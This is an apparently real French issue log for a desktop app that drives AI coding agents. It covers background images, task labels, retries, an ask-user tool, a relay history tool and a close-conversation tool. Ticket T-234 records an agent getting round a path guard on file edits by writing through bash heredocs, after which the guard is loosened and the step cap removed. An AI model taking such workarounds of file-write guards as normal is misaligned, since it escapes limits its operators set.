+Tests : `veilleurAccuse.test.js` (18 cas ; deux mutations vérifiées : sans la condition `accuses`, et accusé pris pour une réponse, les tests échouent). **Non vérifié en réel** : aucun essai entre deux postes ; il faut les deux postes en version neuve pour voir un accusé.
+
+### T-252 — Fonds merveilles : presque que des parcs, presque pas d'art
+
+**Type** bug · **Prio** P2 · **Statut** fait · **Créé** 2026-12-15 · **Clos** 2026-12-15
+
+**Constat** (utilisateur) : les fonds sont ennuyeux, des photos de parcs et de monuments, et leur choix est incompréhensible. Demande : de meilleures sources, art généré par IA compris.
+
+**Mesuré** : le catalogue comptait 471 lieux, 24 peintures et 14 sculptures. Les 38 œuvres d'art étaient toutes déjà passées : la règle des 200 conversations sans répétition ne laissait plus que des lieux.
+
+**Causes** :
+1. la requête « toutes les peintures » met 60 s, la limite de Wikidata ;
+2. un seul 429 de Commons sur les crédits jette toute la récolte (vu pendant l'essai réel) ;
+3. le tirage ne pesait pas les sources : le nombre de fiches décidait.
+
+**Correction** :
+- peintures demandées mouvement par mouvement (18, environ 1 s chacun), les moins fournis d'abord ; pauses de 10 s ; crédits réessayés, lots déjà lus conservés ;
+- nouvelle source « art IA » : Civitai, thème paysage, tout public, 3 images par auteur au plus ;
+- source tirée avant l'œuvre : art 60 %, IA 30 %, lieux 10 % ; une case par source dans Apparence ;
+- les nouvelles images en hauteur sont écartées (plein écran, il n'en restait qu'une bande) ;
+- `VERSION_CATALOGUE` relance le rafraîchissement sans attendre 7 jours.
+
+**Essai réel** (hors application, 2026-12-15) : 472 peintures en 6 min 30 et environ 300 images IA en quelques secondes, sans erreur. **Non vérifié** : le rendu dans la webview.
+
+### T-240 — Fonds merveilles : une image jamais affichée, aucune couleur extraite
+
+**Type** bug · **Prio** P2 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-12-09
+
+**Constat** (2026-12-09, capture de l'utilisateur, page Projets) : le cartouche affiche « La Nuit étoilée … Image indisponible : fond normal rétabli ». Le journal (`app.jsonl`, scope `ui`) relève deux pannes distinctes.
+
+1. **Image** : `fonds : image non chargée`, toujours pour `Q45585` (La Nuit étoilée), à chaque tirage depuis le 2026-12-08. Avec curl, `Special:FilePath/…?width=1920` redirige vers `thumb.wikimedia.org/…/1920px-…`, qui répond **422 « Original too large to thumbnail (JPEG over 512 MiB) »**. Le fichier choisi (version Google Art Project) ne peut être réduit à aucune taille : 250, 500, 1280 et 1920 px renvoient aussi 422 ; 1024, 2048 et 2560 px renvoient 400. Le test du catalogue de départ vérifiait le crédit, pas que la vignette se charge vraiment.
+2. **Couleurs** : 80 fois `fonds : palette non extraite … miniature absente de la réponse de Commons` (par exemple Q391338, Q28361, Q877391). L'API `imageinfo` renvoie maintenant `thumburl` sur **`thumb.wikimedia.org`** (avec des paramètres `utm_*`), et non plus sur `upload.wikimedia.org`. Or `HOTES_IMAGE` (`ui/src/fondsCatalogue.ts`) n'accepte que `commons` et `upload`. **Aucune œuvre n'a donc jamais eu ses couleurs accordées.**
+
+**Piste** :
+- Remplacer le fichier de La Nuit étoilée par une version de taille raisonnable.
+- Ajouter `thumb.wikimedia.org` aux hôtes autorisés et vérifier qu'il renvoie bien `Access-Control-Allow-Origin`.
+- Ajouter une vérification en réel du catalogue de départ (script à la demande, pas en CI) : chaque vignette doit répondre 200 avec un type `image/*`.
+- Le choix des fichiers par le rafraîchissement hebdomadaire doit écarter un original trop gros (dimensions dans `imageinfo`).
+
+**Fait** (2026-12-11) :
+- La Nuit étoilée pointe sur un fichier Commons de 4331×3346 px (5,5 Mo) ; l'ancien faisait 44567×35291 px (696 Mo). Vérifié avec curl : `Special:FilePath?width=1920` et la miniature de 250 px répondent 200 `image/jpeg`.
+- `thumb.wikimedia.org` est accepté (`HOTES.miniatures` dans `fondsCatalogue.ts`, `urlMiniature` dans `fondsPaletteCanvas.ts`) ; il renvoie `access-control-allow-origin: *`, avec ou sans `utm_*`. Aucune CSP à élargir (`csp: null`).
+- Le rafraîchissement demande `iiprop=extmetadata|size` et écarte un original de plus de 100 Mo ou de 100 Mpx (`originalTropGros`).
+- `npm run fonds:verifier` (`scripts/verifier-fonds-depart.mjs`, à la demande, hors CI) : 23 vignettes sur 23 en 200 `image/*` ; Wikimedia répond 429 sans User-Agent identifié, le script en envoie un et réessaie.
+Tests : `fondsCatalogue.test.ts`, `fondsPaletteCanvas.test.ts`. **Non vérifié en réel** : rendu et extraction de palette dans la webview.
+
+### T-239 — Tâches de fond toujours illisibles malgré T-233
+
+**Type** bug · **Prio** P2 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-12-09
+
+**Constat** (2026-12-09, capture de l'utilisateur, page Projets, moteur « Claude Perso ») : l'encart « Tâches de fond · 1 en cours » de la barre droite affiche la commande entière (`while systemctl --user is-active -q fumee-…; do sleep 30; done; journalctl … | grep -E … | tail -10 | cut -c40-400`), et la note du fil « Tour terminé — en attente des rapports de 1 tâche(s) de fond… » la reprend, tronquée. L'utilisateur : « les tâches de fond ne sont toujours pas clairement nommées, la commande n'est pas toujours explicite ».
+
+**Ce n'est pas du code périmé** : le sidecar en cours a démarré le 2026-12-09 à 07:22, sur `sidecar/dist-dev` construit le 2026-11-30, qui contient bien `libellesTachesDeFond.js`. Le correctif de T-233 tourne donc et ne suffit pas. T-233 avait été clos sans vérification en réel (« aucun tour Claude réel avec tâche détachée »).
+
+**Pistes non vérifiées** :
+- La table des libellés est créée **par tour** (`creerLibellesTachesDeFond()` dans `claude.ts`, vers la ligne 512). Une tâche lancée dans un tour précédent, ou dont le `tool_use` a été vu avant la création de la table, retombe sur la commande brute.
+- Le `Bash` lanceur n'avait peut-être pas de `description`. L'agent n'est pas obligé d'en donner une, et la règle de repli reprend alors la commande. Il faudrait au minimum un libellé dérivé (premier verbe et nom d'unité, par exemple « Attente de fumee-s4b-0912c ») plutôt que la commande entière.
+- Ordre `task_started` / `background_tasks_changed` (géré par `relier`, mais seulement dans le même tour).
+
+**À relever d'abord** : sur le prochain tour avec une tâche détachée, journaliser pour chaque tâche le `tool_use_id` relié, la présence d'une description et le libellé retenu. Aucune trace ne dit aujourd'hui pourquoi le repli a été pris, ce qui est contraire à la doctrine d'observabilité.
+
+**Fait** (2026-12-11), dans `libellesTachesDeFond.ts` seul (`claude.ts` inchangé) :
+- tables partagées par le processus (FIFO de 500 entrées) au lieu d'une table par tour : une tâche lancée dans un tour précédent garde son libellé ;
+- libellé dérivé (`deriverLibelle`, fonction pure) quand l'appel n'a pas de description : « Attente de <unité> » pour une boucle `systemctl is-active`, « Attente 5 min » pour un `sleep`, sinon programme et premier argument, tronqués à 60 caractères. Jamais la commande entière ;
+- priorité : description de l'appel, puis description du CLI si elle est lisible, puis le dérivé (une description du CLI égale à la commande, ou qui ressemble à du shell, passe par le dérivé) ;
+- journal : une ligne « tâche de fond : libellé résolu » par tâche (`taskId`, `toolUseId`, `descriptionAppel`, `source`, `libelle`).
+Test : `libellesTachesDeFond.test.js` (deux assertions de l'ancien test changées, le comportement voulu ayant changé). **Non vérifié en réel** ; hypothèse : les `task_id` sont uniques entre conversations.
+
+**Retour de l'utilisateur, le même jour** : « tâche de fond toujours aussi obscure ». Deux causes :
+- l'app tournait encore sur l'ancien code (sidecar lancé avant le correctif, `dist-dev` du 2026-12-10) ;
+- le dérivé du premier jet restait pauvre : « c in » pour une boucle `for`, « npm run » sans le nom du script, une URL brute. Et la cause première reste entière : l'agent lance ses `Bash` détachés sans `description` (l'orchestrateur de cette correction l'a fait lui-même).
+
+**Corrigé** :
+- dérivé : en-tête `for` lu et variable de boucle remplacée par ses valeurs (« npm run lint, cliquet, audit (+1 étape) ») ; deux mots gardés pour les outils à sous-commandes (`npm run sidecar:test`, `git push origin`) ; filtres de sortie (`tail`, `grep`, `echo`…) et redirections écartés ; « Attente : curl localhost:8080/health » pour une boucle `until`/`while` ; « Attente 5 min, puis git push origin » ; nombre d'étapes supplémentaires ;
+- à la source : `CONSIGNE_TACHES_DE_FOND` (`paletteTour.ts`) demande à l'agent une `description` lisible pour tout `Bash` lancé en arrière-plan, aux tours interactifs du moteur Claude avec outils intégrés.
+Tests : `libellesTachesDeFond.test.js`, `paletteTour.test.js`. **À vérifier après relance de l'app.**
+
+### T-238 — App de dev cassée en cours d'implémentation : import branché avant son module
+
+**Type** bug · **Prio** P3 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-12-06
+
+**Constat** (2026-12-06, signalé par l'utilisateur, app de dev lancée) : le rechargement à chaud de Vite affiche « [plugin:vite:import-analysis] Failed to resolve import "./fondsDepart" from "src/fondsService.ts" ». Le sous-agent qui implémentait T-237 avait déjà branché la chaîne `fonds*` dans App.tsx, ChatPage.tsx et AgentPage.tsx, alors que `fondsDepart.ts` n'existait pas encore. Le rechargement à chaud recharge chaque fichier dès son enregistrement : l'app a planté jusqu'à la création du fichier.
+
+**Cause** : la consigne « ajouter d'abord, brancher en dernier » (voir T-198) n'a pas été respectée par le sous-agent.
+
+**Piste** : faire figurer cette règle dans la définition de l'agent `implementeur`, et pas seulement dans le texte de chaque délégation. À fermer quand ce sera fait.
+
+**Fait** (2026-12-11) : la définition globale de l'agent `implementeur` (hors dépôt, configuration de l'utilisateur) porte une section « Application lancée : chaque écriture doit rester exécutable » : modules neufs avant tout import qui les vise, retrait d'un export après migration de ses usages, jamais de recompilation d'un bundle servi ni de `npm ci`.
+
+### T-237 — Option « Fonds merveilles » : un chef-d'œuvre derrière chaque conversation, noté et appris
+
+**Type** feat · **Prio** P3 · **Statut** en cours · **Créé** 2026-12-06
+
+**Demande** (2026-12-06, utilisateur) : une option d'apparence. Le fond change à chaque conversation et montre une des plus belles merveilles du monde ou une des plus belles œuvres d'art. Un système simple de notes permet d'apprendre à intervalle régulier et de proposer des contenus plus pertinents, en gardant une grande diversité et une large place à la nouveauté, même quand elle plaît moins.
+
+**Décisions** : nouveau fond à chaque conversation ; lien vers la fiche de l'œuvre ; sources Wikimedia Commons / Wikidata pour commencer ; fond voilé, sans flou ; notes en étoiles de 1 à 5.
+
+**Spec** : [spec-fonds-merveilles.md](spec-fonds-merveilles.md). Elle fixe le catalogue, le profil de goût par étiquettes, le tirage découverte/exploitation avec une part de découverte de 35 % que l'apprentissage ne réduit jamais, le recalcul hebdomadaire et les critères d'acceptation.
+
+**Complément du 2026-12-06** : un vrai onglet « Apparence » dans Configuration, des couleurs de l'interface accordées à l'œuvre, et la fin du contournement du cliquet. Voir la spec §9.
+
+**Lot 2 implémenté le 2026-12-06** (non commité) :
+- un onglet « Apparence » dans Configuration ;
+- `fondsPalette.ts` (logique pure), `fondsThemeDom.ts` et `fondsPaletteCanvas.ts` ;
+- la miniature de 250 px servie par Commons sert à l'extraction, car la redirection de `Special:FilePath` n'a pas d'en-tête CORS ;
+- les plafonds du cliquet sont relevés de façon visible : ChatPage de 2526 à 2528, ProvidersPage de 2766 à 2772 ; AgentPage tient dans le sien.
+
+Lint, typecheck, tests de l'interface (1 244) et audit passent. Non vérifié en réel : le fondu `@property` dans WebKitGTK, l'extraction par canvas dans la webview, le rendu sur de vraies œuvres.
+
+**Implémenté le 2026-12-06** (non commité). Lint, typecheck, tests de l'interface (1 220) et audit passent. `npm run verif` complet a été refusé, car l'app de dev tournait : `cargo test` et les tests du sidecar restent à lancer. Le rendu à l'écran et les requêtes Wikidata réelles ne sont pas vérifiés. Écart à la spec §3 : le fond de chaque conversation est rangé dans l'état `fonds-conversations` plutôt que dans le document de session, car ChatPage et AgentPage sont à leur plafond de cliquet.
+
+### T-236 — Moteur neutre : une coupure réseau en cours d'étape fait perdre le tour entier
+
+**Type** bug · **Prio** P2 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-11-29
+
+**Constat** (2026-11-29, capture de l'utilisateur, onglet Projets, moteur « Swiftask », modèle `claude-opus-5`) : après une vingtaine d'appels `bash` réussis, le tour s'arrête sur « Erreur : erreur réseau: terminated ». Le tour est enregistré en `error`, sans `doneInfo`.
+
+**Cause relevée dans le code** (lecture seule) : `sidecar/src/neutralAgent.ts`, autour de la ligne 1011 : toute exception pendant la lecture du flux SSE (ici `terminated`, levée par le client HTTP quand le serveur ferme la connexion) devient `errorMessage: "erreur réseau: …"`, et la boucle s'arrête. Il n'y a aucune nouvelle tentative de l'étape, alors que l'historique est intact et qu'on pourrait la rejouer.
+
+**Piste** (non tranchée) : rejouer l'étape une ou deux fois, avec un délai, quand la coupure arrive avant tout appel d'outil exécuté pour cette étape. Journaliser chaque tentative pour ne pas avoir d'échec muet.
+
+**Non vérifié en réel** : cause côté Swiftask (délai serveur, proxy) non établie.
+
+**Fait** (2026-12-11) : `sidecar/src/neutralReprise.ts`. Une exception pendant l'appel ou la lecture du flux d'une étape (dont « terminated ») rejoue l'étape avec le même historique, deux fois au plus, après 2 s puis 5 s ; l'arrêt du tour interrompt l'attente. Les outils d'une étape ne s'exécutant qu'après la fin de son flux, une coupure précède toujours tout outil de l'étape : la reprise ne rejoue jamais d'effet de bord. Le texte partiel déjà affiché reste, suivi d'une note « [flux coupé, nouvelle tentative n/2] » ; seule l'étape réussie entre dans l'historique. Chaque coupure est journalisée en `warn` (scope `neutral`) : message, `err.cause`, étape, temps écoulé, tentative. Après deux échecs : « erreur réseau: … (cause : …) — après 2 nouvelles tentatives ». Test : `neutralRepriseQuestion.test.js` (faux serveur SSE qui coupe la socket). **Non vérifié en réel.**
+
+**Mesures du 2026-11-29** (`usage/events.jsonl`) : 3 tours Swiftask en `erreur réseau: terminated` ce jour-là, contre 18 réussis (10:22, 21:58, 21:59). Aucun avant le 29. La coupure de 21:59 arrive environ une minute après le début d'un tour court (36 k tokens d'entrée) : ce n'est donc ni la taille du fil, ni le délai d'inactivité de 300 s du client HTTP. **Trou d'observabilité** : le moteur ne garde que `err.message` (« terminated »), alors que la vraie raison est dans `err.cause` (par exemple « other side closed », ou un délai dépassé). Il n'écrit rien non plus au journal pour chaque étape. À corriger en même temps que la nouvelle tentative : journaliser `err.cause`, le numéro de l'étape et le temps écoulé depuis le début du flux.
+
+### T-235 — Moteur neutre (« Swiftask ») : question à l'utilisateur impossible, outil inconnu appelé à la place
+
+**Type** bug · **Prio** P2 · **Statut** fait · **Clos** 2026-12-11 · **Créé** 2026-11-29
+
+**Constat** (2026-11-29, observé par l'utilisateur, onglet Projets, moteur « Swiftask » = moteur neutre `sidecar/src/neutralAgent.ts`) : l'agent appelle l'outil `C_b87__clarify_question__16251` pour poser une question ; l'appel finit en échec (✗) et l'agent écrit : « L'outil de questions ne répond pas dans cette session ; je poserai les arbitrages en texte ». Le même travail, sur le moteur Claude, utilise `mcp__studio__ask_user` sans incident.
+
+**Cause relevée dans le code** (lecture seule, non vérifiée à l'exécution) : la table `TOOLS` de `neutralAgent.ts` (vers la ligne 586) n'expose que `read_file`, `list_dir`, `search`, `search_knowledge`, `write_file`, `edit_file`, `bash` ; aucun outil de question. Le dispatch renvoie `outil inconnu: …` (lignes 561 et 1226). Hypothèses non vérifiées : le modèle suit la consigne de palette (`sidecar/src/paletteTour.ts`) qui annonce `mcp__studio__ask_user`, et/ou des outils injectés côté serveur par Swiftask (le nom `C_<id>__clarify_question__<n>` n'est pas un nom d'IAction).
+
+**Piste** (non tranchée) : exposer un outil `ask_user` dans le moteur neutre, branché sur le pont de `sidecar/src/askUser.ts` (chunk `permission_request` de nom `AskUserQuestion`, réponse renvoyée par `claude.permission`), seulement sur les tours interactifs ; et ne plus annoncer `mcp__studio__ask_user` dans la consigne de palette quand le moteur ne le fournit pas.
+
+**Non vérifié en réel** : aucun tour réel sur le moteur neutre n'a été relancé pour reproduire l'échec.
+
+**Fait** (2026-12-11) : `sidecar/src/neutralQuestion.ts` expose l'outil `ask_user` au moteur neutre, sur les tours interactifs seulement (`interactive: true` dans `neutral.start`, envoyé par la page Projets via `ui/src/envoiProjet.ts` et `ui/src/sidecar.ts`). Le pont est celui du moteur Claude : chunk `permission_request` au nom `mcp__studio__ask_user`, réponse par `neutral.permission` (`deny` = question ignorée), questions en attente rendues « sans réponse » à l'arrêt du tour. Hors interactif, l'outil n'est pas déclaré. `paletteTour.ts::composerInstructionSysteme` prend un paramètre `moteur` : le moteur neutre annonce `ask_user`, plus `mcp__studio__ask_user` ; le moteur neutre injecte désormais cette consigne dans son message système (copie, tours interactifs). La table `TOOLS` est extraite dans `neutralOutilsDef.ts` (cliquet). Tests : `neutralRepriseQuestion.test.js`, `paletteTour.test.js`. **Non vérifié en réel** : aucun tour Swiftask, modale de question non observée sur ce moteur.
+
+### T-234 — Moteur neutre sans agent : tours coupés à 24 étapes en pleine implémentation, contexte à 202 %
+
+**Type** bug · **Prio** P1 · **Statut** ouvert · **Créé** 2026-11-27
+
+**Constat** (2026-11-27, observé par l'utilisateur, onglet Projets) : moteur « Swiftask » (passe par le moteur neutre, `sidecar/src/neutralAgent.ts`), agent « Aucun (manuel) », mode Autonome, modèle `claude-opus-5`. Les tours s'arrêtent régulièrement sur « Tour interrompu : l'agent a atteint son nombre maximum d'étapes » (subtype `max_turns`), en pleine tâche d'implémentation multi-fichiers. Un tour observé : 2 010 050 tokens en entrée, 12 090 en sortie, jauge Contexte à 202 %.
+
+**Piste relevée dans le code** (lecture seule, non vérifiée à l'exécution) : sans agent sélectionné, `ui/src/envoiProjet.ts` (vers la ligne 390) envoie `maxTurns` non défini ; `sidecar/src/neutralAgent.ts` (vers la ligne 1019) applique alors `DEFAULT_MAX_TURNS = 24`, plafond dur à 500. Le moteur Claude (SDK) n'applique pas ce plafond, d'où l'écart ressenti.
+
+**Facteurs aggravants relevés dans le code** (à vérifier) :
+- `edit_file` et `write_file` du moteur neutre refusent les chemins hors du répertoire du projet. L'arbre de travail se trouvant hors de ce répertoire, l'agent consomme des étapes en échecs, puis contourne par `bash` (heredoc).
+- Chaque étape renvoie tout l'historique : d'où ~2 M de tokens d'entrée sur un seul tour (coût, et contexte au-delà de 100 %).
+
+**Pistes (non tranchées)** :
+1. Revoir le défaut `maxTurns` en mode manuel, ou le rendre réglable dans le panneau LLM.
+2. Proposer un bouton « Continuer » sur le bandeau `max_turns`.
+3. Vérifier pourquoi la jauge Contexte dépasse 100 % sans compactage sur le moteur neutre.
+4. Revoir le refus des chemins hors répertoire du projet par `edit_file` / `write_file` (étapes perdues en échecs).
+
+**Cause du dépassement de la jauge Contexte** : non comprise à ce stade.
+
+**Correction partielle (2026-11-27, décision de l'utilisateur : « pas besoin de limite »)** : `DEFAULT_MAX_TURNS` et le plafond 500 supprimés de `sidecar/src/neutralAgent.ts`. Sans `maxTurns`, la boucle ne s'arrête plus qu'à la réponse finale ou sur arrêt manuel ; un agent qui fixe `maxTurns` reste respecté. `docs/protocol.md` mis à jour. Tests sidecar : 87 fichiers, 0 échec. Piste 4 traitée le même jour (accord de l'utilisateur) : en mode Autonome (`bypassPermissions`), `resolveSafePath` ne refuse plus les chemins hors projet et développe `~` ; la garde reste dans les autres modes, et la garde des secrets (T-220) dans tous. Test `neutralAgentPur` étendu, test protocole n6 passé en `acceptEdits`. Piste 3 comprise et corrigée le même jour : la jauge n'était pas une occupation mais le CUMUL des prompts de toutes les étapes de la boucle (le `done` neutre n'émettait pas `contextTokens`, l'UI retombait sur `usage.inputTokens` cumulé — 8,4 M affichés pour une fenêtre de 1 M). Le `done` neutre émet désormais `contextTokens` = prompt du dernier appel (convention de `claude.ts`) ; `usage` reste cumulé pour le coût. Assertion ajoutée au test protocole n1. Tests sidecar : 87 fichiers, 0 échec. Reste hors périmètre : le bouton « Compacter » n'existe que pour le moteur Claude.
+
+**Revu le 2026-11-29** (capture de l'utilisateur, onglet Projets, moteur « Swiftask ») : jauge « Contexte 180 % · 1,8 M/1 M ». Le dernier tour terminé du fil n'a pas de `contextTokens` (usage cumulé `inputTokens` 1 784 461) : c'est encore l'ancien code qui tourne. `sidecar/dist-dev/neutralAgent.js` date du 2026-11-27 22:43, le correctif de 23:06 ; le sidecar n'a pas été reconstruit depuis. Les tours déjà enregistrés sans mesure garderont le chiffre faux jusqu'au premier tour terminé sur le code corrigé. **Non vérifié en réel** tant que l'app n'est pas relancée sur un sidecar reconstruit.
+Revu à nouveau le même jour, onglet 11 : « 309 % · 3,1 M/1 M », tour précédent sans `contextTokens` (`inputTokens` cumulé 3 070 314). Même cause : `dist-dev` toujours au 2026-11-27 22:43. `scripts/dev.sh` le reconstruit au lancement (`a-jour.mjs`) : il suffit de relancer l'app.
+
+### T-233 — Tâches de fond illisibles : la commande brute du `Bash` détaché au lieu de sa description
+
+**Type** bug · **Prio** P3 · **Statut** fait · **Clos** 2026-11-25 · **Créé** 2026-11-25
+
+**Constat** (capture, page Projets) : l'encart « Tâches de fond » de la barre droite et la note « Tour terminé — en attente des rapports… » affichaient la commande entière (`until ! systemctl --user is-active -q … ; tail -3 …`, `cd … && sed -i …`), deux fois la même pour deux tâches distinctes : impossible de savoir ce qui tourne. Le CLI met la commande dans la `description` de `background_tasks_changed` ; la description écrite pour un humain est dans l'entrée de l'appel d'outil lanceur.
+
+**Fait** : `sidecar/src/libellesTachesDeFond.ts` mémorise `input.description` de chaque `tool_use` du fil (hors `Task`/`Agent`, dont la description de tâche est déjà la leur et sert à les retirer de l'encart, T-206) ; `task_started` relie `task_id` → `tool_use_id` ; `claude.ts` substitue ce libellé dans la liste des tâches, et réémet `background_tasks` quand `task_started` arrive après la liste (ordre non garanti par le SDK). Repli : la description du CLI, comme avant.
+
+**Tests** : `sidecar/test/libellesTachesDeFond.test.js`. **Non vérifié en réel** : aucun tour Claude réel avec tâche détachée (le sidecar en cours n'a pas le code tant qu'il n'est pas relancé).
+
+### T-232 — Historique consultable du veilleur : retrouver une demande et suivre un tour
+
+**Type** feat · **Prio** P1 · **Statut** fait · **Clos** 2026-11-25 · **Créé** 2026-11-25
+
+**Origine** : demande déposée par un poste distant dans la boîte du relais, le 2026-11-25. Pour répondre à « quelles demandes du veilleur portent sur tel sujet », l'agent du poste a dû faire une quinzaine d'appels d'outils. Il a dû croiser `etat.json`, `fils.json`, `app.jsonl` et les transcripts de deux dossiers de compte, puis rechercher chaque session par son texte.
+
+**Constats** (vérifiés dans le code) :
+- `etat.json` liste les messages traités sans leur texte. `fils.json` relie un fil à sa session, mais il est purgé à 8 jours (`RETENTION_MS`, voulu) et ne connaît la session qu'à la FIN du tour (`veilleurLanceur.ts`, `memoriserSession` après le `done`), alors que le chunk `init` la porte dès le début.
+- Le journal « tour lancé » / « tour terminé » ne donne ni la session, ni l'objet de la demande, ni le dossier de sessions réellement utilisé.
+- Le compte `perso` n'ajoute aucun `CLAUDE_CONFIG_DIR` : le CLI écrit dans le dossier hérité de l'environnement de lancement de l'appli. « compte: perso » au journal ne dit donc pas où chercher le transcript.
+- Une fois le message retiré de la boîte, seul le transcript garde le texte de la demande.
+
+**À faire** :
+1. `<config>/veilleur/historique.jsonl`, en ajout seul et jamais purgé par le veilleur. Une ligne par étape de chaque message : `recu`, `lance` (dès l'`init`) et `termine`. Champs : `le`, `id`, `fil`, `de`, `objet` (1re ligne non vide, 120 caractères au plus), `statut`, `coutUsd`, `sessionId`, `compte`, `dossierSessions` (le `CLAUDE_CONFIG_DIR` effectif, sinon `~/.claude`). La ligne `recu` porte le texte de la demande, la ligne `termine` celui de la réponse **tel qu'il est parti** (le texte de remplacement si la réponse a été retenue pour secret). Chaque texte est borné à 64 Ko et marqué tronqué au-delà. Une écriture qui échoue donne une ligne `warn` et ne bloque jamais le tour.
+2. Session connue au lancement : au chunk `init`, `memoriserSession` dans `fils.json`, une ligne `lance` dans l'historique et le journal « tour lancé — session » avec `sessionId`. « tour terminé » reçoit aussi `sessionId` et `dossierSessions`.
+3. Outil MCP `mcp__iaction__veilleur_historique(query?, depuis?, fil?)`, sur le modèle de `search_chat`. Il cherche sans tenir compte de la casse ni des accents dans l'objet et les textes, et rend une entrée par message (dernière étape connue, extrait autour de la correspondance, 20 résultats au plus, du plus récent au plus ancien). Lecture seule.
+4. `fils.json` reste plafonné à 8 jours. Son en-tête renvoie à l'historique.
+
+**Hors périmètre** : la consigne et les garde-fous du veilleur, et une vue dans l'interface (à faire après, sur le même fichier).
+
+**Fait** :
+- `sidecar/src/veilleurHistorique.ts` (nouveau) : `historique.jsonl` à côté de `fils.json`, ajout seul (`appendFile`), jamais purgé. Une ligne par étape (`recu`, `lance`, `termine`) avec les champs de la spec plus `etape`, `texte` et `tronque` ; objet = 1re ligne non vide, 120 caractères ; textes bornés à 64 Ko, coupés sur une frontière de caractère ; `noter` ne lève jamais (échec ⇒ ligne `warn`, même si le journal lève) ; `dossierSessionsEffectif` (variable de l'appli, sinon `~/.claude`) ; recherche et rendu purs (`chercherHistorique`, `formaterRecherche`), horloge et chemin injectés ;
+- `veilleurLanceur.ts` : au chunk `init`, `memoriserSession` dans `fils.json`, ligne `lance` et journal « tour lancé — session » (`sessionId`, `compte`, `dossierSessions`) ; l'écriture de fin de tour attend celle de l'init (jamais deux écritures de `fils.json` à la fois) ; « tour terminé » porte `sessionId` et `dossierSessions` ; un échec de mémorisation à l'init se dit (`error`) sans bloquer le tour ;
+- `veilleurCycle.ts` : ligne `recu` avant le tour ; ligne `termine` avec le texte TEL QU'IL EST PARTI (texte de remplacement si retenu pour secret, ligne de suspension et lignes de refus de pièces comprises). Statuts : `repondu`, `retenu`, `suspendu`, `interrompu`, `refuse` (demande refusée, répondue), `interrompu-repris` (tour interrompu signalé à la reprise), `non-depose` (le dépôt a échoué : le texte n'est pas parti) ; `veilleurService.ts` : câblage (`<dossier>/historique.jsonl`) ;
+- `outilVeilleurHistorique.ts` (nouveau) et `knowledge.ts` : outil `mcp__iaction__veilleur_historique(query?, depuis?, fil?)`, lecture seule, insensible à la casse et aux accents, une entrée par message, 20 au plus, du plus récemment reçu au plus ancien, extraits bornés ; `chatHistory.ts` : `fold` exporté ; `docs/protocol.md` mis à jour ;
+- `veilleurFils.ts` : l'en-tête renvoie à l'historique ; `fils.json` reste plafonné à 8 jours.
+
+**Décisions hors spec** :
+- l'outil n'est PAS exposé dans un tour du veilleur (même règle que `relais_*`, `composerOutilsIaction`) : un message venu d'un autre studio ne doit pas pouvoir se faire rendre les demandes et réponses passées ;
+- `depuis` filtre et trie sur la date de RÉCEPTION (1re étape connue) ; `fil` est une égalité exacte ;
+- les demandes refusées (profondeur, plafond…) et répondues sont notées (`recu` puis `termine` `refuse`) ; les messages ignorés (réponses, infos, déjà traités, émetteur non écouté) ne le sont pas ;
+- un redépôt réussi à une relève suivante (réponse restée `non-depose`) n'ajoute pas de ligne.
+
+**Tests** : `sidecar/test/veilleurHistorique.test.js` (11 cas : ajout, objet, troncature 64 Ko, écriture qui échoue, dossier de sessions, recherche par mot-clé, accents, depuis, fil, 20 au plus, fichier absent, lignes illisibles, outil, exposition), `veilleurLanceur.test.js` (session notée dès l'init avant le done, tour coupé, mémoire des fils cassée), `veilleurCycle.test.js` (recu/termine, retenu pour secret, suspension, interruption, non-depose, refus, historique muet, reprise), `veilleurCoffre.test.js` (liste des outils d'un tour du veilleur : `veilleur_historique` absent, présent dans un tour ordinaire). Mutation vérifiée : sans le crochet `init` du lanceur, les cas de session précoce sont rouges.
+
+**Non vérifié en réel** : aucun tour Claude réel ni vrai broker ; le sidecar en cours n'a ni l'outil ni l'historique tant qu'il n'est pas relancé ; le chunk `init` réel porte `sessionId` (lu dans `claude.ts`), mais la valeur n'a pas été observée sur un tour du veilleur ; le dossier de sessions n'est pas confronté au dossier où le CLI écrit réellement.
+
+### T-231 — L'agent ferme lui-même sa conversation quand on le lui demande (outil `fermer_conversation`)
+
+**Type** feat · **Prio** P2 · **Statut** fait · **Clos** 2026-11-25 · **Créé** 2026-11-25
+
+**Besoin** : dire à l'agent de la page Projets « ferme cette conversation » et que l'onglet se ferme, au lieu qu'il réponde de le faire soi-même. Fermer un onglet n'est pas destructif : la conversation reste dans le panneau « Sessions ».
+
+**Fait** (sur le patron exact de `compacter`, T-216) :
+- `sidecar/src/fermerConversationOutil.ts` : outil `mcp__studio__fermer_conversation` du serveur `studio`, entrée `raison` obligatoire ; émet le chunk `fermeture_demandee`, journalise (`info`, canal `claude`) et répond que l'onglet se fermera à la fin du tour. Description : à n'appeler que sur demande explicite de l'utilisateur. Auto-autorisé (`outilStudioSansValidation`) : pas de modale. Exposé aux tours `interactive` hors chat pur, y compris sous `modeleVerrouille` ; annoncé dans l'instruction système (`ANNONCE_FERMER_CONVERSATION`) seulement quand il est exposé ;
+- UI : `parseFermetureDemandee` (`protocole.ts`), callback `onFermetureDemandee` (`sidecar.ts`), `ConvRuntime.fermetureDemandee` (éphémère, jamais persisté, posé par `envoiProjet.ts`) ; feuille pure `fermetureDemandee.ts` : `conversationsAFermer` (fermeture demandée, plus de streaming, file vide : un `/compact` ou un message en file passe avant) et `messageFermetureAgent` ; effet d'`AgentPage.tsx` qui ferme par `closeConversationTabs` puis pose le bandeau « L'agent a fermé la conversation — elle reste dans Sessions. » ; « Arrêter » annule la demande ;
+- protocole : `docs/protocol.md` (ligne du chunk et paragraphe), témoin `fixtures/protocole/claude-fermeture-demandee-chunk.json`.
+
+**Tests** : `sidecar/test/fermerConversationOutil.test.js` (cœur, fabrique, vrai sidecar : exposition selon `interactive`, `chatOnly`, `modeleVerrouille`), `paletteTour.test.js` (annonce présente seulement si l'outil est exposé), `temoins.test.js` (`testTemoinFermetureDemandee`), `ui/src/fermetureDemandee.test.ts`, `ui/src/protocole.test.ts`.
+
+**Course fermée en relecture** (2026-11-25) : entre la sortie de file et le passage à `streaming` du tour suivant, `handleSend` fait plusieurs `await` ; dans cette fenêtre la conversation paraissait au repos et l'onglet se serait fermé pendant le démarrage du tour. Corrigé : un message qui part de la file annule la fermeture demandée (envoyer après la demande, c'est vouloir continuer).
+
